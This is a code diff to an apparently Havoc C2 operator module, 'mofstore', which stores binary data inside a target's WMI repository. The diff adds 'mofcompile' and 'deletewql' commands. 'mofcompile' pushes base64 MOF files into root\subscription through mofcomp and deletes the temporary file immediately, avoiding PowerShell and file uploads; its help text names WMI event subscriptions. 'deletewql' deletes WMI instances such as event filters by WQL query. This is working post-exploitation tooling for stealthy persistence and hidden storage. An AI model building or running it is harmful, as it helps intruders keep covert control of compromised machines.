@@ -62,6 +62,8 @@ CMD_STORE = 1
 CMD_READ = 2
 CMD_LIST = 3
 CMD_CLEAN = 4
+CMD_MOFCOMPILE_B64 = 5
+CMD_DELETE_WQL_B64 = 6
 
 F_CLEAN_ALL = 1  # flag bit0: clean removes ALL instances of class AND deletes the class itself
 
@@ -294,7 +296,7 @@ def _run_bof(demon, label, cmd_id, flags, ns, cls, key, data_b64="", sha="", siz
 def ms_help(demonID, *param):
     """Print operator help (runs locally — no task sent to target)."""
     demon = Demon(demonID)
-    demon.ConsoleWrite(demon.CONSOLE_INFO, """mofstore — binary storage inside WMI CIM repository (OBJECTS.DATA)
+    demon.ConsoleWrite(demon.CONSOLE_INFO, r"""mofstore — binary storage inside WMI CIM repository (OBJECTS.DATA)
 
 Usage:
   mofstore store <key> (--file LOCAL | --text STR | --b64 B64) [--cls NAME] [--ns NS]
@@ -305,6 +307,13 @@ Usage:
       List stored keys in class.
   mofstore clean [<key> | --all] [--cls NAME] [--ns NS]
       Delete one key (--key / positional) or all instances + the CIM class itself (--all).
+  mofstore mofcompile --file sub.mof [--ns root\subscription]
+      Compile an inline base64-delivered .mof into any namespace via mofcomp (temp .mof deleted
+      immediately, no PowerShell and no file upload on C2). Useful for WMI event subscriptions.
+  mofstore deletewql "<WQL SELECT>" [--ns root\subscription]
+      Delete matching instances by WQL using pure C COM DeleteInstance (never drops class
+      definitions). Example for cleaning a subscription filter by Name:
+      mofstore deletewql 'SELECT __PATH FROM __EventFilter WHERE Name = "MyFilter"' --ns root\subscription
 
 Defaults: --ns root\\cimv2  --cls CIM_VaultRecord
 Notes:
@@ -443,6 +452,60 @@ def ms_read(demonID, *param):
     return True
 
 
+def ms_mofcompile(demonID, *param):
+    """Compile a local .mof file on the target into --ns via inline base64 MOF (cmd=5)."""
+    demon = Demon(demonID)
+    try:
+        cfg = _parse_opts(param, {"file": True, "ns": True})
+    except ValueError as e:
+        demon.ConsoleWrite(demon.CONSOLE_ERROR, "mofstore mofcompile: %s" % e)
+        return False
+    if "file" not in cfg:
+        demon.ConsoleWrite(demon.CONSOLE_ERROR, "mofstore mofcompile: pass --file LOCAL.mof")
+        return False
+    ns = cfg.get("ns") or r"root\subscription"
+    try:
+        mof_bytes = open(os.path.expanduser(cfg["file"]), "rb").read()
+    except Exception as e:
+        demon.ConsoleWrite(demon.CONSOLE_ERROR, "mofstore mofcompile: cannot read file (%s)" % e)
+        return False
+    if not mof_bytes:
+        demon.ConsoleWrite(demon.CONSOLE_ERROR, "mofstore mofcompile: MOF file is empty")
+        return False
+    # Default MOF namespace pragma is left to the file if present; pass target namespace to mofcomp -N:.
+    b64s = b64encode(mof_bytes).decode("ascii")
+    res, txt = _run_bof(demon, "mofstore mofcompile", CMD_MOFCOMPILE_B64, 0, ns, "CIM_VaultRecord", "",
+                        data_b64=b64s, wait=120)
+    ok = "mofcomp exit code = 0" in txt
+    for line in txt.splitlines():
+        if "mofcomp" in line.lower() or "MOF" in line or line.startswith("[-]"):
+            demon.ConsoleWrite(demon.CONSOLE_INFO, line[:300])
+    return ok
+
+
+def ms_deletewql(demonID, *param):
+    """Delete instances matching a WQL SELECT via pure C COM DeleteInstance (cmd=6)."""
+    demon = Demon(demonID)
+    try:
+        cfg = _parse_opts(param, {"ns": True})
+    except ValueError as e:
+        demon.ConsoleWrite(demon.CONSOLE_ERROR, "mofstore deletewql: %s" % e)
+        return False
+    if not cfg["_pos"]:
+        demon.ConsoleWrite(demon.CONSOLE_ERROR, "mofstore deletewql: pass a WQL SELECT query, e.g. 'SELECT __PATH FROM __EventFilter WHERE Name = \"X\"'")
+        return False
+    wql = " ".join(cfg["_pos"])
+    ns = cfg.get("ns") or r"root\subscription"
+    b64w = b64encode(wql.encode("utf-8")).decode("ascii")
+    res, txt = _run_bof(demon, "mofstore deletewql", CMD_DELETE_WQL_B64, 0, ns, "CIM_VaultRecord", "",
+                        data_b64=b64w, wait=90)
+    lines = [l for l in txt.splitlines() if "DELETE_WQL_B64" in l]
+    ok = any("failure(s)" in l and ", 0 failure(s)" in l for l in lines)
+    for l in lines:
+        demon.ConsoleWrite(demon.CONSOLE_INFO if ok else demon.CONSOLE_ERROR, l)
+    return ok
+
+
 def ms_list(demonID, *param):
     demon = Demon(demonID)
     try:
@@ -491,6 +554,7 @@ def mofstore_main(demonID, *param):
     table = {
         "help": ms_help, "-h": ms_help, "--help": ms_help,
         "store": ms_store, "read": ms_read, "list": ms_list, "clean": ms_clean,
+        "mofcompile": ms_mofcompile, "deletewql": ms_deletewql,
     }
     fn = table.get(sub)
     if fn is None:
@@ -517,6 +581,12 @@ RegisterCommand(ms_list, "mofstore", "list",
 RegisterCommand(ms_clean, "mofstore", "clean",
                 "Delete one stored key, or all instances + the CIM class with --all",
                 0, "[<key> | --all] [--cls NAME] [--ns NS]", "mofstore clean --all")
+RegisterCommand(ms_mofcompile, "mofstore", "mofcompile",
+                "Compile a local .mof file into target namespace via inline base64 mofcomp (temp .mof deleted immediately)",
+                0, "--file LOCAL.mof [--ns root\\subscription]", "mofstore mofcompile --file sub.mof --ns root\\subscription")
+RegisterCommand(ms_deletewql, "mofstore", "deletewql",
+                "Delete matching WMI instances by WQL via pure C COM DeleteInstance (no PowerShell, classes untouched)",
+                0, "<WQL SELECT> [--ns root\\subscription]", "mofstore deletewql 'SELECT __PATH FROM __EventFilter WHERE Name = \"X\"'")
 RegisterCommand(ms_help, "mofstore", "help", "Show mofstore help", 0, "", "mofstore help")
 
 try:
